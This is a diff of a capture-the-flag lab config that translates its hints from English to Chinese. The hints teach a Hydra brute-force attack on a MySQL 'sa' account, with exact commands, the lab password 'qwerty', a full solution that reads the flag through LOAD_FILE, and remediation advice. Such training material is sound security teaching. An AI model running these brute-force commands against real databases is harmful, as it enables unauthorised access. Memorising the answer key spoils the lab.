@@ -25,182 +25,169 @@ hints:
   - id: 1
     unlock_after_minutes: 0
     text: |
-      ## Understanding Credential Brute Force Attacks
+      ## 理解凭据暴力破解攻击
 
-      A **brute force attack** is a systematic method of discovering valid
-      credentials by trying many username/password combinations until a
-      successful login is found. This is one of the most fundamental
-      attack techniques in penetration testing.
+      **暴力破解攻击** 是一种系统化的方法：不断尝试大量用户名/密码组合，直到找到成功的登录。这是渗透测试中最基础的攻击手法之一。
 
-      ### Types of Password Attacks
+      ### 密码攻击的类型
 
-      | Attack Type       | Description                                  |
-      |-------------------|----------------------------------------------|
-      | **Brute Force**   | Try every possible combination               |
-      | **Dictionary**    | Try passwords from a wordlist                |
-      | **Hybrid**        | Dictionary words with modifications          |
-      | **Credential Stuffing** | Use leaked credentials from breaches   |
-      | **Password Spray** | One password against many usernames          |
+      | 攻击类型 | 说明 |
+      |---------|------|
+      | **暴力破解** | 尝试所有可能的组合 |
+      | **字典攻击** | 从字典文件中尝试密码 |
+      | **混合攻击** | 对字典单词做变形后尝试 |
+      | **撞库** | 使用数据泄露中流出的凭据 |
+      | **密码喷洒** | 用一个密码去尝试大量用户名 |
 
-      ### Why Brute Force Works Against Databases
+      ### 暴力破解为何对数据库有效
 
-      Database services are particularly vulnerable to brute force because:
+      数据库服务尤其容易受到暴力破解，原因是：
 
-      - **No account lockout** by default in MySQL/MariaDB
-      - **No rate limiting** on authentication attempts
-      - **No CAPTCHA** or multi-factor authentication
-      - **Predictable usernames** (root, sa, admin, dba)
-      - **Weak password policies** are common in internal systems
+      - MySQL/MariaDB 默认**没有账户锁定**
+      - **没有速率限制**，认证尝试不受约束
+      - **没有 CAPTCHA** 或多因素认证
+      - **用户名可预测**（root、sa、admin、dba）
+      - 内部系统普遍**口令策略薄弱**
 
-      ### The Risk to Organizations
+      ### 对组织的风险
 
-      When database credentials are brute-forced:
+      当数据库凭据被暴力破解后：
 
-      1. Attackers gain access to all stored data
-      2. Data exfiltration becomes possible
-      3. Data manipulation or deletion may occur
-      4. The database may be used as a pivot point for further attacks
-      5. Ransomware operators may encrypt database files
+      1. 攻击者获得对所有存储数据的访问
+      2. 数据外传成为可能
+      3. 数据可能被篡改或删除
+      4. 数据库可能被用作进一步攻击的跳板
+      5. 勒索软件团伙可能加密数据库文件
 
-      ### What You Will Learn
+      ### 你将学到什么
 
-      In this lab, you will use an automated tool to brute force the
-      password for the `sa` database account. The password is intentionally
-      weak to demonstrate why strong password policies are essential.
+      本练习中，你将使用自动化工具对 `sa` 数据库账户的密码进行暴力破解。该密码被刻意设置得很弱，以说明为什么强口令策略必不可少。
 
   - id: 2
     unlock_after_minutes: 5
     text: |
-      ## Introduction to Hydra
+      ## Hydra 简介
 
-      **Hydra** (THC-Hydra) is a fast, flexible, and widely-used network
-      login cracker. It supports numerous protocols including MySQL,
-      SSH, FTP, HTTP, SMB, and many more.
+      **Hydra**（THC-Hydra）是一款快速、灵活且广泛使用的网络登录破解器。它支持众多协议，包括 MySQL、SSH、FTP、HTTP、SMB 等。
 
-      ### Installing Hydra
+      ### 安装 Hydra
 
-      Hydra is pre-installed on Kali Linux. On other systems:
+      Hydra 在 Kali Linux 上已预装。在其他系统上：
 
       ```bash
       sudo apt update
       sudo apt install -y hydra
       ```
 
-      ### Basic Hydra Syntax
+      ### Hydra 基本语法
 
       ```bash
       hydra [options] <target> <protocol>
       ```
 
-      Or using the URL-style syntax:
+      或使用 URL 风格语法：
 
       ```bash
       hydra [options] <protocol>://<target>
       ```
 
-      ### Key Hydra Options
+      ### Hydra 关键选项
 
-      | Option       | Description                               |
-      |-------------|-------------------------------------------|
-      | `-l <user>` | Single username                           |
-      | `-L <file>` | Username list file                        |
-      | `-p <pass>` | Single password                           |
-      | `-P <file>` | Password list file                        |
-      | `-t <n>`    | Number of parallel tasks (threads)        |
-      | `-f`        | Stop after first valid pair found         |
-      | `-v`        | Verbose mode                              |
-      | `-V`        | Show each attempt (very verbose)          |
-      | `-s <port>` | Specify non-default port                  |
-      | `-o <file>` | Output results to file                    |
+      | 选项 | 说明 |
+      |-----|------|
+      | `-l <user>` | 单个用户名 |
+      | `-L <file>` | 用户名列表文件 |
+      | `-p <pass>` | 单个密码 |
+      | `-P <file>` | 密码列表文件 |
+      | `-t <n>` | 并行任务数（线程） |
+      | `-f` | 找到第一组有效凭据后停止 |
+      | `-v` | 详细模式 |
+      | `-V` | 显示每次尝试（非常详细） |
+      | `-s <port>` | 指定非默认端口 |
+      | `-o <file>` | 将结果输出到文件 |
 
-      ### Supported Protocols for Databases
+      ### 支持哪些数据库协议
 
-      Hydra supports several database protocols:
+      Hydra 支持多种数据库协议：
 
       - `mysql` - MySQL / MariaDB
       - `mssql` - Microsoft SQL Server
       - `postgres` - PostgreSQL
       - `oracle-listener` - Oracle
 
-      For this lab, you will use the `mysql` protocol module.
+      本练习中，你将使用 `mysql` 协议模块。
 
   - id: 3
     unlock_after_minutes: 10
     text: |
-      ## Hydra MySQL Brute Force in Detail
+      ## 详解 Hydra 的 MySQL 暴力破解
 
-      ### MySQL Module Syntax
+      ### MySQL 模块语法
 
       ```bash
       hydra -l <username> -P <wordlist> mysql://<target>
       ```
 
-      Or equivalently:
+      或等价写法：
 
       ```bash
       hydra -l <username> -P <wordlist> <target> mysql
       ```
 
-      ### Choosing a Wordlist
+      ### 选择字典
 
-      Kali Linux includes several useful wordlists:
+      Kali Linux 自带若干实用的字典：
 
-      | Wordlist Path                                    | Size    | Purpose          |
-      |--------------------------------------------------|---------|------------------|
-      | `/usr/share/wordlists/rockyou.txt`               | 14M     | General passwords|
-      | `/usr/share/seclists/Passwords/Common-Credentials/10-million-password-list-top-100.txt` | Small | Top 100 |
-      | `/usr/share/seclists/Passwords/Common-Credentials/best1050.txt` | Small | Common 1050 |
-      | `/usr/share/wordlists/fasttrack.txt`             | Small   | Quick brute force|
+      | 字典路径 | 大小 | 用途 |
+      |---------|-----|------|
+      | `/usr/share/wordlists/rockyou.txt` | 14M | 通用密码 |
+      | `/usr/share/seclists/Passwords/Common-Credentials/10-million-password-list-top-100.txt` | 小 | 前 100 名 |
+      | `/usr/share/seclists/Passwords/Common-Credentials/best1050.txt` | 小 | 常见 1050 |
+      | `/usr/share/wordlists/fasttrack.txt` | 小 | 快速暴力破解 |
 
-      **Note:** The `rockyou.txt` file may need to be decompressed first:
+      **注意：** `rockyou.txt` 文件可能需要先解压：
 
       ```bash
       sudo gunzip /usr/share/wordlists/rockyou.txt.gz
       ```
 
-      ### Important Considerations
+      ### 重要注意事项
 
-      - **Thread count:** MySQL can handle many concurrent connections,
-        but too many threads may cause instability. Start with `-t 4`.
-      - **Wordlist selection:** Start with smaller wordlists before
-        trying larger ones. The password in this lab is common and will
-        be found in most standard wordlists.
-      - **Stop on success:** Use `-f` to stop immediately when valid
-        credentials are found.
+      - **线程数：** MySQL 可以承受大量并发连接，但线程过多可能导致不稳定。从 `-t 4` 开始。
+      - **字典选择：** 先用较小的字典，再尝试较大的。本练习中的密码很常见，标准字典中都能找到。
+      - **成功即停：** 使用 `-f` 在发现有效凭据时立即停止。
 
-      ### The Target Password
+      ### 目标密码
 
-      The `sa` account in this lab uses a weak, commonly-used password.
-      It will be found in most standard wordlists including `rockyou.txt`
-      and `fasttrack.txt`. The password is: `qwerty`
+      本练习中的 `sa` 账户使用一个很弱且常见的密码。它在大多数标准字典中都能找到，包括 `rockyou.txt` 与 `fasttrack.txt`。密码是：`qwerty`
 
-      This is one of the top 10 most commonly used passwords worldwide.
+      这是全球使用最广泛的前 10 个密码之一。
 
   - id: 4
     unlock_after_minutes: 15
     text: |
-      ## Step-by-Step Workflow for This Lab
+      ## 本练习的分步工作流程
 
-      ### Step 1: Install Required Tools
+      ### 第 1 步：安装所需工具
 
-      Ensure Hydra and the MySQL client are available:
+      确保 Hydra 与 MySQL 客户端可用：
 
       ```bash
       sudo apt update
       sudo apt install -y hydra default-mysql-client
       ```
 
-      ### Step 2: Verify the Target Service
+      ### 第 2 步：确认目标服务
 
-      Confirm MySQL is running on the target:
+      确认目标上 MySQL 正在运行：
 
       ```bash
       nmap -sV -p 3306 <target>
       ```
 
-      ### Step 3: Prepare Your Wordlist
+      ### 第 3 步：准备字典
 
-      Check that a suitable wordlist exists:
+      检查是否存在合适的字典：
 
       ```bash
       # Check for rockyou
@@ -213,8 +200,7 @@ hints:
       ls -la /usr/share/wordlists/fasttrack.txt
       ```
 
-      If no wordlists are available, create a small one with common
-      passwords:
+      如果没有任何字典，可以创建一个包含常见密码的小字典：
 
       ```bash
       cat > /tmp/passwords.txt << 'EOF'
@@ -231,60 +217,60 @@ hints:
       EOF
       ```
 
-      ### Step 4: Launch Hydra
+      ### 第 4 步：启动 Hydra
 
-      Run the brute force attack:
+      运行暴力破解攻击：
 
       ```bash
       hydra -l sa -P /usr/share/wordlists/rockyou.txt mysql://<target> -t 4 -f -V
       ```
 
-      ### Step 5: Verify Discovered Credentials
+      ### 第 5 步：验证发现的凭据
 
-      When Hydra finds the password, test it manually:
+      Hydra 找到密码后，手动测试一下：
 
       ```bash
       mysql --ssl-verify-server-cert=0 -u sa -p<discovered_password> -h <target>
       ```
 
-      ### Step 6: Retrieve the Flag
+      ### 第 6 步：获取 Flag
 
-      Once authenticated, read the flag:
+      认证成功后，读取 Flag：
 
       ```sql
       SELECT LOAD_FILE('/tmp/flag.txt');
       ```
 
-      ### Step 7: Document the Results
+      ### 第 7 步：记录结果
 
-      Note the discovered credentials and submit the flag.
+      记下发现的凭据并提交 Flag。
 
   - id: 5
     unlock_after_minutes: 20
     text: |
-      ## Exact Commands for This Lab
+      ## 本练习的确切命令
 
-      ### Install Tools
+      ### 安装工具
 
       ```bash
       sudo apt install -y hydra default-mysql-client
       ```
 
-      ### Run Hydra with rockyou.txt
+      ### 用 rockyou.txt 运行 Hydra
 
       ```bash
       hydra -l sa -P /usr/share/wordlists/rockyou.txt mysql://<target> -t 4 -f
       ```
 
-      ### Run Hydra with fasttrack.txt (Faster)
+      ### 用 fasttrack.txt 运行 Hydra（更快）
 
       ```bash
       hydra -l sa -P /usr/share/wordlists/fasttrack.txt mysql://<target> -t 4 -f
       ```
 
-      ### Run Hydra with Custom Wordlist
+      ### 用自定义字典运行 Hydra
 
-      If standard wordlists are not available:
+      如果标准字典不可用：
 
       ```bash
       cat > /tmp/passwords.txt << 'EOF'
@@ -303,42 +289,42 @@ hints:
       hydra -l sa -P /tmp/passwords.txt mysql://<target> -t 4 -f -V
       ```
 
-      ### Verify Credentials After Discovery
+      ### 发现后验证凭据
 
       ```bash
       mysql --ssl-verify-server-cert=0 -u sa -pqwerty -h <target>
       ```
 
-      ### Retrieve the Flag
+      ### 获取 Flag
 
       ```bash
       mysql --ssl-verify-server-cert=0 -u sa -pqwerty -h <target> -e "SELECT LOAD_FILE('/tmp/flag.txt');"
       ```
 
-      ### Troubleshooting
+      ### 故障排查
 
-      If Hydra fails to connect:
-      - Check that port 3306 is open: `nmap -p 3306 <target>`
-      - Ensure the `mysql` module is available: `hydra -U mysql`
-      - Try reducing threads: `-t 1`
+      如果 Hydra 无法连接：
+      - 检查 3306 端口是否开放：`nmap -p 3306 <target>`
+      - 确认 `mysql` 模块可用：`hydra -U mysql`
+      - 尝试减少线程：`-t 1`
 
-      If Hydra runs but does not find the password:
-      - Make sure your wordlist contains common passwords
-      - The password `qwerty` should be in any standard wordlist
-      - Try the custom wordlist above
+      如果 Hydra 运行了但没有找到密码：
+      - 确认你的字典包含常见密码
+      - 密码 `qwerty` 应当出现在任何标准字典中
+      - 试试上面的自定义字典
 
   - id: 6
     unlock_after_minutes: 25
     text: |
-      ## Complete Solution Walkthrough
+      ## 完整解题过程
 
-      ### Step 1: Run the Brute Force Attack
+      ### 第 1 步：运行暴力破解攻击
 
       ```bash
       hydra -l sa -P /usr/share/wordlists/rockyou.txt mysql://<target> -t 4 -f
       ```
 
-      **Expected Output:**
+      **预期输出：**
       ```
       Hydra v9.5 (c) 2023 by van Hauser/THC & David Maciejak
 
@@ -351,15 +337,15 @@ hints:
       Hydra (https://github.com/vanhauser-thc/thc-hydra) finished
       ```
 
-      The discovered credentials are: `sa` / `qwerty`
+      发现的凭据是：`sa` / `qwerty`
 
-      ### Step 2: Verify the Credentials
+      ### 第 2 步：验证凭据
 
       ```bash
       mysql --ssl-verify-server-cert=0 -u sa -pqwerty -h <target> -e "SELECT CURRENT_USER();"
       ```
 
-      **Expected Output:**
+      **预期输出：**
       ```
       +----------------+
       | CURRENT_USER() |
@@ -368,13 +354,13 @@ hints:
       +----------------+
       ```
 
-      ### Step 3: Retrieve the Flag
+      ### 第 3 步：获取 Flag
 
       ```bash
       mysql --ssl-verify-server-cert=0 -u sa -pqwerty -h <target> -e "SELECT LOAD_FILE('/tmp/flag.txt');"
       ```
 
-      **Expected Output:**
+      **预期输出：**
       ```
       +---------------------------------------------------+
       | LOAD_FILE('/tmp/flag.txt')                         |
@@ -383,36 +369,35 @@ hints:
       +---------------------------------------------------+
       ```
 
-      ### Alternative: Using fasttrack.txt (Faster)
+      ### 备选：使用 fasttrack.txt（更快）
 
       ```bash
       hydra -l sa -P /usr/share/wordlists/fasttrack.txt mysql://<target> -t 4 -f
       ```
 
-      This completes in seconds since `fasttrack.txt` is much smaller
-      and `qwerty` is near the top of most wordlists.
+      由于 `fasttrack.txt` 小得多，而且 `qwerty` 在大多数字典中位置靠前，这一步几秒即可完成。
 
-      ### Key Takeaways
+      ### 关键要点
 
-      - **Hydra** is a powerful network login cracker supporting MySQL
-      - Weak passwords like `qwerty` are discovered in seconds
-      - MySQL has no default brute force protection (no lockout)
-      - The `-f` flag stops Hydra after the first valid credential
-      - Always verify discovered credentials manually before proceeding
-      - Strong passwords and account lockout policies prevent brute force
-      - Rate limiting and fail2ban can mitigate automated attacks
+      - **Hydra** 是支持 MySQL 的强大网络登录破解器
+      - 像 `qwerty` 这样的弱密码几秒内就会被发现
+      - MySQL 默认没有暴力破解防护（无账户锁定）
+      - `-f` 标志让 Hydra 在拿到第一组有效凭据后停止
+      - 继续之前务必手动验证发现的凭据
+      - 强密码与账户锁定策略可以防止暴力破解
+      - 速率限制和 fail2ban 可以缓解自动化攻击
 
-      ### Remediation Recommendations
+      ### 修复建议
 
-      For the penetration test report:
-      - Enforce minimum password length of 12+ characters
-      - Require password complexity (upper, lower, numbers, symbols)
-      - Implement account lockout after 5 failed attempts
-      - Configure `max_connect_errors` in MySQL to block repeated failures
-      - Use `fail2ban` to block IPs with excessive failed logins
-      - Consider certificate-based authentication for database access
+      用于渗透测试报告：
+      - 强制密码最小长度为 12 个字符以上
+      - 要求密码复杂度（大写、小写、数字、符号）
+      - 5 次失败尝试后实施账户锁定
+      - 在 MySQL 中配置 `max_connect_errors` 以阻止重复失败
+      - 使用 `fail2ban` 封禁失败登录过多的 IP
+      - 考虑为数据库访问采用基于证书的认证
 
-      Submit the flag value to complete this lab.
+      提交 Flag 值以完成本练习。
 
 credentials:
   - username: "sa"
